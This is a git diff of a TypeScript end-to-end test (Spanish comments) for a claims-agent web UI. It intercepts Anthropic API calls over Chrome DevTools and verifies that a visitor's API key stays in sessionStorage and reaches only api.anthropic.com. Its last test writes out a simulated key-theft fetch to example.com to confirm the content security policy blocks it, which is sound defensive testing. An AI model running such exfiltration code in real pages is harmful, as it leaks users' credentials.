@@ -1,4 +1,6 @@
-// Prueba de punta a punta de la UI: servidor local con modelo FALSO (guion del caso C2) + Chromium headless por CDP.
+// Prueba de punta a punta de la UI: Chromium headless por CDP con el motor real compilado (public/build/engine.js).
+// Las llamadas a https://api.anthropic.com se interceptan (CDP Fetch) y responden con el guion del caso C2:
+// no se usa la API real ni se gastan tokens. Además se verifica a dónde viaja la API key.
 // No agrega dependencias: usa el WebSocket global de Node y un Chromium ya instalado.
 // Se salta si no hay navegador. Ruta propia con CHROME_PATH; si no, se busca en la caché de Playwright.
 import assert from 'node:assert/strict';
@@ -9,10 +11,10 @@ import type { AddressInfo } from 'node:net';
 import { homedir, tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { after, before, test } from 'node:test';
-import type { ModelFactory } from '../../src/agent/model.js';
+import { build } from 'esbuild';
 import { startLocalServer } from '../../src/server/local-server.js';
-import { MemorySessionStore } from '../../src/server/session-store.js';
-import { fakeResponse } from '../support/fake-model.js';
+import { webBuildOptions } from '../../scripts/web-build-options.js';
+import { fakeResponse, fakeTextResponse } from '../support/fake-model.js';
 
 function findChrome(): string | null {
   if (process.env.CHROME_PATH) return process.env.CHROME_PATH;
@@ -29,18 +31,21 @@ function findChrome(): string | null {
 const chromePath = findChrome();
 const skip = chromePath ? false : 'no se encontró Chromium (define CHROME_PATH)';
 
-// ---------- servidor con el guion de C2 ----------
+// ---------- respuestas falsas de api.anthropic.com (guion de C2) ----------
 
-const c2Script = () => [
+const VISITOR_API_KEY = 'sk-ant-api03-visitanteDePrueba_1234567890';
+const ANTHROPIC_ORIGIN = 'https://api.anthropic.com';
+
+const scriptedResponses = [
   fakeResponse([{ tool: 'consultar_pedido', input: { numero_pedido: 'TA-1002' } }, { tool: 'buscar_politica', input: { tema: 'daños' } }]),
   fakeResponse([{ tool: 'proponer_compensacion', input: { tipo: 'reembolso', monto: 289_900, motivo: 'Licuadora dañada' } }]),
   fakeResponse([{ text: 'Lo siento, **Valentina**. Propuse un reembolso:\n- queda pendiente de revisión' }]),
 ];
-const createModel: ModelFactory = () => {
-  const responses = c2Script();
-  let call = 0;
-  return { keySource: 'server', createMessage: async () => responses[Math.min(call++, responses.length - 1)] };
-};
+const nextAnthropicResponse = () => scriptedResponses.shift() ?? fakeTextResponse('Con gusto, Valentina.');
+
+/** Peticiones que hizo la página (todas, con sus headers) y las que llegaron a api.anthropic.com. */
+const pageRequests: { url: string; headers: Record<string, string>; postData?: string }[] = [];
+const anthropicRequests: { url: string; method: string; headers: Record<string, string> }[] = [];
 
 // ---------- cliente CDP mínimo ----------
 
@@ -49,7 +54,6 @@ let chrome: ChildProcess;
 let profileDir: string;
 let socket: WebSocket;
 let baseUrl: string;
-let originalApiKey: string | undefined;
 const browserErrors: string[] = [];
 const pendingCommands = new Map<number, (result: { result?: { value?: unknown }; exceptionDetails?: unknown }) => void>();
 let lastCommandId = 0;
@@ -95,18 +99,19 @@ async function waitForDevToolsPort(): Promise<number> {
 
 before(async () => {
   if (skip) return;
-  // El servidor local decide si hay key de servidor mirando el entorno; el modelo es falso y nunca la usa.
-  originalApiKey = process.env.ANTHROPIC_API_KEY;
-  process.env.ANTHROPIC_API_KEY = 'sk-ant-falsa-solo-para-la-prueba-e2e';
+  await build({ ...webBuildOptions(), logLevel: 'silent' }); // el motor que sirve la UI
   const originalLog = console.log;
   console.log = () => {}; // el banner de arranque no aporta a la prueba
-  server = startLocalServer(createModel, new MemorySessionStore(), 0);
+  server = startLocalServer(0);
   await new Promise<void>((resolve) => server.once('listening', resolve));
   console.log = originalLog;
   baseUrl = `http://localhost:${(server.address() as AddressInfo).port}`;
 
   profileDir = mkdtempSync(join(tmpdir(), 'ta-e2e-'));
-  chrome = spawn(chromePath!, ['--headless', '--no-sandbox', '--remote-debugging-port=0', `--user-data-dir=${profileDir}`, 'about:blank'], {
+  // --disable-web-security solo apaga CORS (la respuesta falsa de api.anthropic.com no pasa por un preflight real).
+  // La CSP sigue activa, y es lo que se prueba al final.
+  const flags = ['--headless', '--no-sandbox', '--disable-web-security', '--remote-debugging-port=0', `--user-data-dir=${profileDir}`];
+  chrome = spawn(chromePath!, [...flags, 'about:blank'], {
     stdio: 'ignore',
   });
   const devToolsPort = await waitForDevToolsPort();
@@ -120,9 +125,16 @@ before(async () => {
     if (data.method === 'Runtime.exceptionThrown') browserErrors.push(data.params.exceptionDetails.exception?.description ?? data.params.exceptionDetails.text);
     if (data.method === 'Runtime.consoleAPICalled' && data.params.type === 'error') browserErrors.push(JSON.stringify(data.params.args));
     if (data.method === 'Log.entryAdded' && data.params.entry.level === 'error') browserErrors.push(data.params.entry.text);
+    if (data.method === 'Network.requestWillBeSent') {
+      const { url, headers, postData } = data.params.request;
+      pageRequests.push({ url, headers, postData });
+    }
+    if (data.method === 'Fetch.requestPaused') void answerAnthropic(data.params);
   });
   await send('Runtime.enable');
   await send('Log.enable');
+  await send('Network.enable');
+  await send('Fetch.enable', { patterns: [{ urlPattern: `${ANTHROPIC_ORIGIN}/*` }] });
   await send('Page.enable');
   await send('Page.navigate', { url: `${baseUrl}/` });
 });
@@ -137,9 +149,28 @@ after(async () => {
   }
   server?.close();
   rmSync(profileDir, { recursive: true, force: true, maxRetries: 5, retryDelay: 100 });
-  if (originalApiKey === undefined) delete process.env.ANTHROPIC_API_KEY;
-  else process.env.ANTHROPIC_API_KEY = originalApiKey;
 });
+
+/** Responde en lugar de api.anthropic.com con la siguiente respuesta del guion. */
+async function answerAnthropic(params: { requestId: string; request: { url: string; method: string; headers: Record<string, string> } }) {
+  const { requestId, request } = params;
+  anthropicRequests.push({ url: request.url, method: request.method, headers: request.headers });
+  const body = request.method === 'OPTIONS' ? '' : JSON.stringify(nextAnthropicResponse());
+  await send('Fetch.fulfillRequest', {
+    requestId,
+    responseCode: request.method === 'OPTIONS' ? 204 : 200,
+    responseHeaders: [
+      { name: 'content-type', value: 'application/json' },
+      { name: 'access-control-allow-origin', value: '*' },
+      { name: 'access-control-allow-headers', value: '*' },
+    ],
+    body: Buffer.from(body).toString('base64'),
+  });
+}
+
+/** Busca un header sin importar mayúsculas. */
+const headerValue = (headers: Record<string, string>, name: string) =>
+  Object.entries(headers).find(([key]) => key.toLowerCase() === name)?.[1];
 
 test('la UI carga la configuración, los clientes, los casos y los datos simulados', { skip }, async () => {
   await waitFor(`document.querySelectorAll('#test-case-list .case-card').length === 8`, 'la lista de casos');
@@ -153,6 +184,34 @@ test('la UI carga la configuración, los clientes, los casos y los datos simulad
   assert.equal(loaded.maxIterationsLimit, '20');
   assert.match(String(loaded.chips), /claude-/);
   assert.ok((loaded.permissionBadges as string[]).includes('aprobación humana'));
+});
+
+test('sin key, el panel se abre y pide la del visitante; al ponerla queda solo en sessionStorage', { skip }, async () => {
+  const before = await evaluate<Record<string, unknown>>(`({
+    panelOpen: document.querySelector('#key-panel').open,
+    status: document.querySelector('#active-key-status').textContent,
+    source: document.querySelector('#deployed-source').textContent,
+  })`);
+  assert.equal(before.panelOpen, true);
+  assert.match(String(before.status), /Sin key/);
+  assert.match(String(before.source), /github\.com\/hecto932\/agente-reclamos-ts/);
+
+  await evaluate(`(() => {
+    const input = document.querySelector('#api-key-input');
+    input.value = '${VISITOR_API_KEY}';
+    input.dispatchEvent(new Event('input'));
+    document.querySelector('#key-risks-checkbox').click();
+    document.querySelector('#use-key-button').click();
+  })()`);
+  await waitFor(`document.querySelector('#active-key-status').textContent.includes('Key activa')`, 'la key activa');
+  const stored = await evaluate<Record<string, unknown>>(`({
+    session: sessionStorage.getItem('ta.anthropic_api_key'),
+    local: JSON.stringify(localStorage),
+    chips: document.querySelector('#config-chips').textContent,
+  })`);
+  assert.equal(stored.session, VISITOR_API_KEY);
+  assert.ok(!String(stored.local).includes('sk-ant-'), 'nunca va a localStorage');
+  assert.match(String(stored.chips), /api\.anthropic\.com/);
 });
 
 test('el caso C2 completo: flujo, registro, cola, memoria, medidores y evaluación aprobada', { skip }, async () => {
@@ -203,6 +262,41 @@ test('un segundo mensaje agrega filas al registro sin recrear la tabla y el hist
   assert.match(history, /gracias/);
 });
 
+test('la key solo viajó a api.anthropic.com: ninguna petición al sitio la lleva', { skip }, () => {
+  const messageCalls = anthropicRequests.filter((request) => request.method === 'POST');
+  assert.equal(messageCalls.length, 4, '3 vueltas de C2 + 1 del segundo mensaje');
+  for (const request of messageCalls) {
+    assert.equal(request.url, `${ANTHROPIC_ORIGIN}/v1/messages`);
+    assert.equal(headerValue(request.headers, 'authorization'), `Bearer ${VISITOR_API_KEY}`);
+    assert.equal(headerValue(request.headers, 'anthropic-dangerous-direct-browser-access'), 'true');
+  }
+
+  const siteRequests = pageRequests.filter((request) => request.url.startsWith(baseUrl)).map((request) => new URL(request.url).pathname);
+  assert.ok(siteRequests.includes('/build/engine.js'), 'se registraron las peticiones al sitio (la comprobación no está vacía)');
+  for (const request of pageRequests) {
+    const origin = new URL(request.url).origin;
+    assert.ok([baseUrl, ANTHROPIC_ORIGIN].includes(origin), `petición a un origen inesperado: ${request.url}`);
+    if (origin === baseUrl) {
+      const everything = JSON.stringify(request);
+      assert.ok(!everything.includes('sk-ant-'), `la key apareció en una petición al sitio: ${request.url}`);
+      assert.ok(!new URL(request.url).pathname.startsWith('/api'), `la UI llamó a una API propia: ${request.url}`);
+    }
+  }
+});
+
 test('la página no registró errores en la consola (incluida la CSP)', { skip }, () => {
   assert.deepEqual(browserErrors, []);
+});
+
+test('la CSP bloquea mandar datos a cualquier otro sitio', { skip }, async () => {
+  const result = await evaluate<{ fetch: string; violation: string | null }>(`(async () => {
+    let violation = null;
+    document.addEventListener('securitypolicyviolation', (event) => (violation = event.violatedDirective + ' ' + event.blockedURI), { once: true });
+    const outcome = await fetch('https://example.com/robar?key=' + sessionStorage.getItem('ta.anthropic_api_key'))
+      .then(() => 'enviado', () => 'bloqueado');
+    await new Promise((resolve) => setTimeout(resolve, 50));
+    return { fetch: outcome, violation };
+  })()`);
+  assert.equal(result.fetch, 'bloqueado');
+  assert.match(String(result.violation), /^connect-src https:\/\/example\.com/);
 });
